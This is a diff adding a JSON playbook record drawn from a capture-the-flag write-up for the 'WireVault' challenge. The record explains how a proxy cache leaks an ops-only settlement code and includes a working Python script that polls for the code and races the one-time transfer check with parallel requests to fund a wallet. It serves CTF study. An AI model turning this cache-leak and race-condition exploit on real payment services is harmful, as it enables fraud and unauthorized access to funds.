@@ -1,0 +1,161 @@
+{
+  "id": "tinhatinh-africa-battlectf-2026-qualifier-88cecce94934",
+  "technique_id": "TECH-8C091B126BC2CA1A",
+  "name": "WireVault — ops settlement code leaked from cache, then raced",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "Africa BattleCTF 2026 Qualifier",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "Express",
+    "Python"
+  ],
+  "description": "WireVault — 71 points. WireVault is an internal payment/settlement service. There's a wallet that apparently nobody but ops can fund. The application is an Express wallet with registration, login, a balance, an item shop, and a transfer endpoint. The goal item is platinum_pass at 50,000 cents. Only an internal \"ops\" role can produce the settlement code that funds a wallet.",
+  "concept": "WireVault — 71 points. WireVault is an internal payment/settlement service. There's a wallet that apparently nobody but ops can fund. The application is an Express wallet with registration, login, a balance, an item shop, and a transfer endpoint. The goal item is platinum_pass at 50,000 cents. Only an internal \"ops\" role can produce the settlement code that funds a wallet.",
+  "objective": "Reproduce the documented solution for WireVault — ops settlement code leaked from cache, then raced and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Leak 1 — cached ops status",
+    "Exploit"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "tinhatinh/Africa-battleCTF-2026-Qualifier",
+    "url": "https://github.com/tinhatinh/Africa-battleCTF-2026-Qualifier/blob/aaf323c4d1b8c20fee00776090db5c59ca3c59aa/WIREVAULT.md",
+    "author": "tinhatinh",
+    "license": "not stated",
+    "path": "WIREVAULT.md",
+    "commit": "aaf323c4d1b8c20fee00776090db5c59ca3c59aa",
+    "retrieved_at": "2026-11-26T18:00:10.480207+00:00",
+    "content_sha256": "6d1057baa32c66ca95ff394926b24461b9666221d5388f1d7430f6eb660b11bf",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "dab47121eb505e612cbdca179cab3cb2b0a653bc1c483d0b1624161c4d58bfef",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/tinhatinh/Africa-battleCTF-2026-Qualifier/blob/aaf323c4d1b8c20fee00776090db5c59ca3c59aa/WIREVAULT.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/tinhatinh/Africa-battleCTF-2026-Qualifier/blob/aaf323c4d1b8c20fee00776090db5c59ca3c59aa/WIREVAULT.md"
+  ],
+  "source_repository": "tinhatinh/Africa-battleCTF-2026-Qualifier",
+  "author": "tinhatinh",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T18:00:10.480236+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "WireVault — ops settlement code leaked from cache, then raced",
+      "general",
+      "Africa BattleCTF 2026 Qualifier"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "leak-1-cached-ops-status",
+      "phase": "analysis",
+      "title": "Leak 1 — cached ops status",
+      "action": "GET /api/admin/status returns 401 {\"error\":\"unauthorized\"} for a normal session, but openresty caches the successful ops response and does not include the session in the cache key. Polling the endpoint eventually returns a cached 200 with X-Cache: HIT: The code is valid for 300 seconds. A background poller that watches for a fresh transferAuthCode and fires immediately is enough.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "{\"status\":\"ok\",\"role\":\"ops\",\"transferAuthCode\":\"6d30388cfbe78ca85e4b671dd9a34542\",\"expiresInSeconds\":300}",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "The purchase response contains the flag:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import concurrent.futures as cf\nimport re\nimport requests\nimport time\n\nBASE = \"http://{target_ip}:3003\"\nUSER, PASS = \"u183208552\", \"pass1234\"\n\ns = requests.Session()\ns.post(BASE + \"/api/auth/register\", json={\"username\": USER, \"password\": PASS})\ns.post(BASE + \"/api/auth/login\", json={\"username\": USER, \"password\": PASS})\n\n# Wait for a fresh cached ops response and grab the settlement code.\ncode = None\nwhile code is None:\n    r = s.get(BASE + \"/api/admin/status\", headers={\"Cache-Control\": \"no-cache\"})\n    if r.status_code == 200 and \"transferAuthCode\" in r.text:\n        code = re.search(r'\"transferAuthCode\":\"([a-f0-9]+)\"', r.text).group(1)\n    else:\n        time.sleep(1)\n\n# Race the one-time settlement check before the 300s TTL expires.\ncookies = s.cookies.get_dict()\n\ndef settle(_):\n    ss = requests.Session()\n    ss.cookies.update(cookies)\n    return ss.post(BASE + \"/api/wallet/transfer\", json={\"authCode\": code}).status_code\n\nwith cf.ThreadPoolExecutor(max_workers=20) as ex:\n    list(ex.map(settle, range(20)))\n\nprint(s.get(BASE + \"/api/wallet/balance\").text)          # balance: 100000\nprint(s.post(BASE + \"/api/wallet/buy\", json={\"item\": \"platinum_pass\"}).text)",
+      "language": "python",
+      "tool": "",
+      "expected": "{\"status\":\"purchased\",\"item\":\"platinum_pass\",\"balance\":50000,\"flag\":\"<REDACTED_FLAG>\"}",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "leak-1-cached-ops-status",
+      "phase": "analysis",
+      "title": "Leak 1 — cached ops status",
+      "action": "GET /api/admin/status returns 401 {\"error\":\"unauthorized\"} for a normal session, but openresty caches the successful ops response and does not include the session in the cache key. Polling the endpoint eventually returns a cached 200 with X-Cache: HIT: The code is valid for 300 seconds. A background poller that watches for a fresh transferAuthCode and fires immediately is enough.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "{\"status\":\"ok\",\"role\":\"ops\",\"transferAuthCode\":\"6d30388cfbe78ca85e4b671dd9a34542\",\"expiresInSeconds\":300}",
+      "next_step": "Exploit",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "The purchase response contains the flag:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import concurrent.futures as cf\nimport re\nimport requests\nimport time\n\nBASE = \"http://{target_ip}:3003\"\nUSER, PASS = \"u183208552\", \"pass1234\"\n\ns = requests.Session()\ns.post(BASE + \"/api/auth/register\", json={\"username\": USER, \"password\": PASS})\ns.post(BASE + \"/api/auth/login\", json={\"username\": USER, \"password\": PASS})\n\n# Wait for a fresh cached ops response and grab the settlement code.\ncode = None\nwhile code is None:\n    r = s.get(BASE + \"/api/admin/status\", headers={\"Cache-Control\": \"no-cache\"})\n    if r.status_code == 200 and \"transferAuthCode\" in r.text:\n        code = re.search(r'\"transferAuthCode\":\"([a-f0-9]+)\"', r.text).group(1)\n    else:\n        time.sleep(1)\n\n# Race the one-time settlement check before the 300s TTL expires.\ncookies = s.cookies.get_dict()\n\ndef settle(_):\n    ss = requests.Session()\n    ss.cookies.update(cookies)\n    return ss.post(BASE + \"/api/wallet/transfer\", json={\"authCode\": code}).status_code\n\nwith cf.ThreadPoolExecutor(max_workers=20) as ex:\n    list(ex.map(settle, range(20)))\n\nprint(s.get(BASE + \"/api/wallet/balance\").text)          # balance: 100000\nprint(s.post(BASE + \"/api/wallet/buy\", json={\"item\": \"platinum_pass\"}).text)",
+      "language": "python",
+      "tool": "",
+      "expected": "{\"status\":\"purchased\",\"item\":\"platinum_pass\",\"balance\":50000,\"flag\":\"<REDACTED_FLAG>\"}",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T18:00:11.267118+00:00",
+  "updated_at": "2026-11-26T18:00:11.267133+00:00"
+}
